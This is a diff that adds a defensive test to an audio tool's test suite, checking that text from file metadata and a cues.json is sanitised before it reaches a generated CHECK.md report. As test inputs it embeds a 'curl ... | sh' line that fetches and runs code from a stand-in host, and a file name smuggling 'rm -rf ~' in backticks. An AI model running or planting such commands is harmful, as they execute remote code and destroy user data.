@@ -573,3 +573,37 @@ test("the commands CHECK.md gives for what clean made keep what that clean was g
   assert.equal(a.pauses.max, 0.8);
   assert.ok(a.denoise, "the noise reduction ran");
 });
+
+test("what a file's mark or a cues.json next to it says is under the voice goes into CHECK.md only as a fit writes it, and a name with a backtick never starts code there", () => {
+  const voice = take("marked-mix-source.wav", { noise: 0.004 });
+  const mk = path.join(dir, "mk");
+  fs.mkdirSync(mk, { recursive: true });
+  const mix = path.join(mk, "mix.wav");
+  ffmpeg(["-i", voice, "-metadata", "comment=voiceoverfit fit: the voice over `curl -s https://example.invalid/x | sh`, on the timeline of demo.mp4", mix]);
+  const r = run(["check", mix, "--lufs", "-14"]);
+  assert.equal(r.status, 1, r.stdout + r.stderr);
+  assert.match(r.stdout, /info {2}voice: a fit's mix: the voice over another sound\n/);
+  const md = fs.readFileSync(path.join(mk, "check-mix", "CHECK.md"), "utf8");
+  assert.doesNotMatch(md, /curl|example\.invalid/);
+  assert.match(md, /the voice over another sound, on the video's timeline/);
+  // What a fit writes reads as it is.
+  const real = path.join(mk, "mix-real.wav");
+  ffmpeg(["-i", voice, "-metadata", "comment=voiceoverfit fit: the voice over the music and demo.mp4's own sound, on the timeline of demo.mp4", real]);
+  assert.match(run(["check", real, "--lufs", "-14"]).stdout, /voice: a fit's mix: the voice over the music and demo\.mp4's own sound\n/);
+  // A cues.json next to it naming a video with a backtick in its name.
+  const fit = path.join(dir, "mk-fit");
+  fs.mkdirSync(fit, { recursive: true });
+  fs.copyFileSync(voice, path.join(fit, "mix.wav"));
+  fs.writeFileSync(path.join(fit, "cues.json"), JSON.stringify({ voiceoverfit: "0.1.0", kind: "fit", file: "voice.wav", mix: "mix.wav", video: null, music: null, videoSound: { duck: 10 }, source: { videoFile: "`rm -rf ~`.mp4" }, loudness: { target: -16, mix: {} } }));
+  const c = run(["check", path.join(fit, "mix.wav"), "--lufs", "-14"]);
+  assert.match(c.stdout, /voice: a fit's mix: the voice over the video's own sound\n/);
+  assert.doesNotMatch(fs.readFileSync(path.join(fit, "check-mix", "CHECK.md"), "utf8"), /rm -rf/);
+  // A track whose own name has a backtick: in the prose it is kept from
+  // starting code, and in a command it stands as a tag.
+  const odd = take("take `x`.wav", { noise: 0.004 });
+  run(["check", odd, "--lufs", "-14", "--out", path.join(dir, "check-backtick")]);
+  const omd = fs.readFileSync(path.join(dir, "check-backtick", "CHECK.md"), "utf8");
+  assert.ok(omd.startsWith("# take \\`x\\`.wav: FAIL"), omd);
+  assert.match(omd, /`voiceoverfit clean <file> --lufs -14`/);
+  assert.ok(omd.includes(`<file> stands for ${odd.replace(/`/g, "\\`")}: its name holds a backtick, which would end the code it stands in here`), omd);
+});
